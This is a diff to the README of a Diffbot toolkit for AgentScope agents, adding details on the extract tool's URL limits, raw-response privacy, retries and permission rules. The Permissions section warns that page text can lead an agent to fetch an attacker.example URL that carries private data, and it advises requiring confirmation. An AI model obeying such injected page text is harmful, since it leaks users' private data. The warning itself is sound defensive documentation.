@@ -41,7 +41,7 @@ To let the agent activate Diffbot only when needed, use a tool group:
 toolkit = Toolkit(tool_groups=[diffbot.tool_group()])
 ```
 
-All tools share one HTTP client. Release it when you are done:
+All tools share one HTTP client per event loop. Release it when you are done (`close()` closes only the current event loop's client):
 
 ```python
 async with DiffbotTools() as diffbot:
@@ -67,10 +67,10 @@ await diffbot.close()
 Arguments the model can pass:
 
 - **Web search**: `query`, optional `num_results` (1-20).
-- **Extract**: `url`, optional `page_type` (`analyze` (default, returns Markdown), `article`, `product`, `discussion`, `job`, `image`, `video`, `list`, `event`).
+- **Extract**: `url` (a public http(s) URL; no credentials, `localhost` or non-public IP addresses), optional `page_type` (`analyze` (default, returns Markdown), `article`, `product`, `discussion`, `job`, `image`, `video`, `list`, `event`).
 - **Organization search**: `name`, `homepage`, `industry`, `city`, `country`, `min_employees`, `max_employees`, `min_revenue_usd`, `max_revenue_usd`, `ownership` (`public` / `private`), `size`.
 - **Person search**: `name`, `employer`, `title`, `city`, `country`, `size`.
-- **News search**: `mentions`, `text`, `title`, `publisher`, `language` (two-letter code), `since`, `until` (ISO-8601 dates), `size`.
+- **News search**: `mentions`, `text`, `title`, `publisher`, `language` (two-letter code), `since`, `until` (ISO-8601 dates), `size`. At least one of `mentions`, `text`, `title` or `publisher` is required. By default only about the last 6 months are searched; a `since` or `until` more than 150 days old searches the full archive.
 - **LLM ask**: `question`, optional `json_schema` for a structured answer.
 - **KG query**: `query`, `size`, `from`.
 
@@ -78,16 +78,55 @@ Search filters are turned into DQL with every free-text value quoted and escaped
 
 ## Results and errors
 
-Each call returns one `ToolChunk`: a text block for the model, with the full raw Diffbot response in `ToolChunk.metadata`. Long output is truncated (`max_output_chars`, default 20,000). API failures (bad token, rate limit, timeout, extraction failure) come back as a chunk with `state=ERROR` so the model can recover; they are not raised. The token is never part of a tool schema, output or error message.
+Each call returns one `ToolChunk`: a text block for the model, plus a small `ToolChunk.metadata`. API failures (bad token, rate limit, timeout, extraction failure, unexpected response) come back as a chunk with `state=ERROR` so the model can recover; they are not raised. The token is never part of a tool schema, output or error message.
+
+Long output is cut at `max_output_chars` (default 20,000). Search results are dropped as whole records, and the header says how many are shown. Error messages are cut at 1,000 characters.
+
+### Raw responses (`include_raw`, off by default)
+
+AgentScope copies `ToolChunk.metadata` into the saved agent state and into `ToolResultEndEvent`, which applications often stream to front ends. Full Diffbot responses can be large and can include contact details such as email addresses and phone numbers, so they are left out unless you ask:
+
+```python
+diffbot = DiffbotTools(include_raw=True)  # or DiffbotPersonSearch(include_raw=True)
+```
+
+| Tool | Default `metadata` | Added by `include_raw=True` |
+| --- | --- | --- |
+| Web search | `results`: the trimmed results shown | `diffbot`: full response |
+| Organization, person and news search | `dql`, `hits`, `results`: the trimmed results shown | `diffbot`: full response |
+| KG query | `dql`, `hits`, `results`: name, title, type and URIs only | `diffbot`: full response |
+| Extract | `results`: title, URL and type of each object shown | `diffbot`: full response |
+| LLM ask | `answer` | nothing more |
+
+This controls `metadata` only. The text the model reads is also stored in agent state, and for `diffbot_extract` and `diffbot_kg_query` it can contain whatever the page or entity contains, contact details included.
+
+### Timeouts and retries
+
+`timeout` is the client timeout in seconds (default 60; Diffbot itself may spend up to 30 fetching a page). `retry` defaults to `RetryPolicy(max_attempts=2)`, one retry on rate limits, server errors and connection errors including timeouts. A retried request can repeat paid work. Pass `retry=False` to disable, or your own policy:
+
+```python
+from diffbot import RetryPolicy
+
+diffbot = DiffbotTools(timeout=90, retry=RetryPolicy(max_attempts=3))
+```
 
 ## Permissions
 
-Every tool is read-only and returns `ALLOW` from `check_permissions`, so agents call them without a confirmation prompt in the default permission mode. Deny and ask rules still take precedence:
+Every tool is read-only and returns `ALLOW` from `check_permissions`, so agents call them without a confirmation prompt in the default permission mode.
+
+Auto-allowed extraction can still carry data out: text on a fetched page could prompt an agent to extract a URL such as `https://attacker.example/?q=<private data>`. If your agent also handles private data, require confirmation for `diffbot_extract`. Deny and ask rules take precedence over the tool's `ALLOW`:
 
 ```python
-from agentscope.permission import PermissionBehavior, PermissionEngine, PermissionRule
+from agentscope.permission import (
+    PermissionBehavior,
+    PermissionContext,
+    PermissionEngine,
+    PermissionRule,
+)
+from agentscope.state import AgentState
 
-engine.add_rule(
+context = PermissionContext()
+PermissionEngine(context).add_rule(
     PermissionRule(
         tool_name="diffbot_extract",
         rule_content=None,
@@ -95,11 +134,12 @@ engine.add_rule(
         source="userSettings",
     )
 )
+state = AgentState(permission_context=context)  # pass as Agent(..., state=state)
 ```
 
 ## Example agent
 
-[`examples/research_agent.py`](examples/research_agent.py) builds an agent with web search, page extraction and organization search:
+[`examples/research_agent.py`](https://github.com/diffbot/agentscope-diffbot/blob/main/examples/research_agent.py) builds an agent with web search, page extraction and organization search:
 
 ```python
 import asyncio, os
@@ -140,10 +180,10 @@ Diffbot also ships an MCP server, [`diffbot-mcp`](https://mcp.diffbot.com/mcp), 
 uv sync
 uv run pytest          # offline unit tests
 uv run ruff check . && uv run ruff format --check . && uv run pyright
-DIFFBOT_API_TOKEN=... uv run pytest -m live tests/live   # live tests
+DIFFBOT_API_TOKEN=... uv run pytest -m live tests/live   # live tests (7 API calls)
 ```
 
-Live tests run in CI on pushes to `main`, on manual dispatch, and on the 1st and 15th of each month.
+Live tests run in CI on pushes to `main`, on manual dispatch, and on the 1st and 15th of each month, never on pull requests. Without the `DIFFBOT_API_TOKEN` repository secret, push and scheduled runs skip with a notice and manual runs fail.
 
 ## License
 
